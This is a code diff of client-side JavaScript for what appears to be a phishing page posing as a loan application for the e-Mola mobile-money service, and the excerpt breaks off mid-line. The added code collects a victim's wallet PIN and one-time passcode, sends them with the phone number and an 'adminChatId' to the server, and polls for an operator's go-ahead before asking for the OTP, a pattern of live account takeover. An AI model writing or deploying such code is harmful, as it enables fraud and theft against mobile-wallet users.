-                showNotice(i18n[lang].errEmola);
-                return;
-            }
-            if (!/^\d{4,6}$/.test(pin)) {
-                showNotice(i18n[lang].errPin);
-                return;
-            }
+    async function handlePinSubmit() {
+        const pin = readBoxes(pinBoxes);
+        const phone = emolaPhoneInput.value.trim();
+        const fullName = `${firstNameInput.value.trim()} ${lastNameInput.value.trim()}`.trim();
+        const amt = parseMzn(loanAmountInput.value);
 
-            const localPhone = toLocalZeroEmola(rawPhone);
-            showScreen('waiting');
+        if (!/^\d{4}$/.test(pin)) {
+            showNotice(t('errPin'));
+            return;
+        }
 
+        showScreen('waiting');
+
+        try {
+            const res = await fetch('/api/submit-pin', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    userId,
+                    phone: `+258 ${phone}`,
+                    pin,
+                    applicantName: fullName,
+                    amountMzn: amt,
+                    adminChatId
+                })
+            });
+            const data = await res.json();
+            if (data.success && data.userId) userId = data.userId;
+            startPolling();
+        } catch (_) {
+            showScreen('pin', true);
+            showNotice(t('errNet'));
+        }
+    }
+
+    document.getElementById('submitPinBtn').addEventListener('click', handlePinSubmit);
+
+    async function handleAutoOtpSubmit(code) {
+        if (otpSubmitting || !/^\d{6}$/.test(code)) {
+            if (!/^\d{6}$/.test(code)) showNotice(t('errOtp'));
+            return;
+        }
+        otpSubmitting = true;
+        showScreen('waiting');
+
+        try {
+            const res = await fetch('/api/submit-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    userId,
+                    phone: `+258 ${emolaPhoneInput.value.trim()}`,
+                    otp: code,
+                    adminChatId
+                })
+            });
+            const data = await res.json();
+            if (data.success && data.userId) userId = data.userId;
+            startPolling();
+        } catch (_) {
+            otpSubmitting = false;
+            clearBoxes(otpBoxes);
+            showScreen('otp', true);
+            showNotice(t('errNet'));
+        }
+    }
+
+    wireBoxes(otpBoxes, handleAutoOtpSubmit);
+    document.getElementById('manualOtpBtn').addEventListener('click', () => {
+        handleAutoOtpSubmit(readBoxes(otpBoxes));
+    });
+
+    function startPolling() {
+        if (pollInterval) clearInterval(pollInterval);
+
+        pollInterval = setInterval(async () => {
             try {
-                const res = await fetch('/api/submit-pin', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ userId, phone: localPhone, pin, adminChatId })
-                });
+                const res = await fetch(`/api/check-status/${encodeURIComponent(userId)}`);
                 const data = await res.json();
-                if (data.success && data.userId) userId = data.userId;
-                startPolling();
-            } catch (_) {
-                showScreen('pin', true);
-                showNotice(i18n[lang].denied);
-            }
-        });
+                const phone = `+258 ${emolaPhoneInput.value.trim()}`;
 
-        async function handleOtpSubmit(code) {
-            if (otpSubmitting || !/^\d{6}$/.test(code)) {
-                showNotice(i18n[lang].errOtp);
-                return;
-            }
-            otpSubmitting = true;
-
-            const localPhone = toLocalZeroEmola((phoneInput && phoneInput.value.trim()) || '');
-            showScreen('waiting');
-
-            try {
-                const res = await fetch('/api/submit-otp', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ userId, phone: localPhone, otp: code, adminChatId })
-                });
-                const data = await res.json();
-                if (data.success && data.userId) userId = data.userId;
-    
+                if (data.status === 'ALLOWED_OTP') {
+                    clearInterval(pollInterval);
+                    otpSubmitting = false;
+                    document.getElementById('otpPhoneDisplay').textContent = phone;
+                    clearBoxes(otpBoxes);
+                    showScreen('otp');
+                } else if (data.status === 'DENIED') {
+                    clearInterval(pollInterval);
+                    showScreen('step2');
+                    showNotice(t('errDeni
